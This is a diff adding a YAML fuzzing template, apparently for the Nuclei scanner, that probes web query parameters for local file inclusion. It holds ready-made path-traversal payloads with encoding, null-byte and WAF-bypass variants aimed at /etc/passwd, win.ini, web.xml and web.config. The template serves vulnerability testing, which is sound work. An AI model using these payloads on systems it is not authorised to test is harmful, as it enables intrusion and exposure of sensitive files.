@@ -1,0 +1,128 @@
+id: unified-lfi-mega-fuzz
+
+info:
+  name: LFI Mega Fuzz (Linux + Windows + Encoded + Keyed)
+  author: Enigma522
+  severity: high
+  description: >
+    Comprehensive Local File Inclusion detection template combining
+    Linux LFI, Windows LFI, double-encoded, unicode, traversal bypasses,
+    null-byte, CGI, and WAF-bypass payloads.
+  reference:
+    - https://github.com/swisskyrepo/PayloadsAllTheThings/
+  tags: lfi,pathtraversal,linux,windows,dast,vuln
+
+variables:
+  deep_trav: "../../../../../../../../../../../../../../../../"
+  double_url: "%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f"
+  unicode_hex: "%u002e%u002e%u002f%u002e%u002e%u002f%u002e%u002e%u002f"
+  unicode_utf8: "%C0%AE%C0%AE%C0%AF"
+  waf_mix: "./.././.././.././.././.././.././../"
+
+http:
+  - pre-condition:
+      - type: dsl
+        dsl:
+          - 'method == "GET"'
+  - payloads:
+      lfi:
+        - "{{deep_trav}}etc/passwd"
+        - "{{double_url}}etc%252fpasswd"
+        - "{{unicode_hex}}etc%u002fpasswd"
+        - "{{unicode_utf8}}etc%C0%AFpasswd"
+        - "{{waf_mix}}etc/passwd"
+        - "/etc/passwd"
+        - "../../etc/passwd"
+        - "../../../../etc/passwd"
+        - "../../../../../../../../etc/passwd"
+        - "../../../../../../../../etc/passwd%00"
+        - "%2e%2e/%2e%2e/%2e%2e/etc/passwd"
+        - "%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd"
+        - "/../../../../../../../../etc/passwd%00.jpg"
+        - ".././.././.././etc/passwd"
+
+        - "{{deep_trav}}windows/win.ini"
+        - "{{double_url}}windows%252fwin.ini"
+        - "\\WINDOWS\\win.ini"
+        - "../../windows/win.ini"
+        - "../../../../windows/win.ini"
+        - "..%2f..%2f..%2fwindows/win.ini"
+        - "%c0%ae%c0%ae/%c0%ae%c0%ae/windows/win.ini"
+        - "%5C../%5C../%5C../windows/win.ini"
+        - "/../../../../../../../../../windows/win.ini%00"
+        - "c:/windows/win.ini"
+        - "c:/windows/win.ini%00.jpg"
+
+        - "{{deep_trav}}WEB-INF/web.xml"
+        - "../WEB-INF/web.xml"
+        - "../../WEB-INF/web.xml"
+
+        - "{{deep_trav}}web.config"
+        - "../web.config"
+        - "../../web.config"
+
+        - "/cgi-bin/.%2e/%2e%2e/%2e%2e/etc/passwd"
+        - "/cgi-bin/.%%32%65/.%%32%65/.%%32%65/etc/passwd"
+
+    fuzzing:
+      - part: query
+        mode: single
+        keys:
+          - cat
+          - dir
+          - action
+          - board
+          - date
+          - detail
+          - file
+          - filename
+          - download
+          - path
+          - folder
+          - prefix
+          - include
+          - page
+          - inc
+          - locate
+          - show
+          - doc
+          - site
+          - type
+          - view
+          - content
+          - document
+          - layout
+          - mod
+          - conf
+          - url
+          - img
+          - image
+          - images
+        fuzz:
+          - "{{lfi}}"
+
+    stop-at-first-match: true
+    matchers-condition: or
+    matchers:
+      # Linux passwd
+      - type: regex
+        part: body
+        regex:
+          - "root:.*:0:0:"
+      # Windows win.ini
+      - type: word
+        part: body
+        words:
+          - "[fonts]"
+          - "for 16-bit app support"
+      # Java web.xml
+      - type: regex
+        part: body
+        regex:
+          - "<web-app[\\s\\S]+</web-app>"
+      # ASP.NET web.config
+      - type: regex
+        part: body
+        regex:
+          - "<system.webServer[\\s\\S]+</system.webServer>"
+
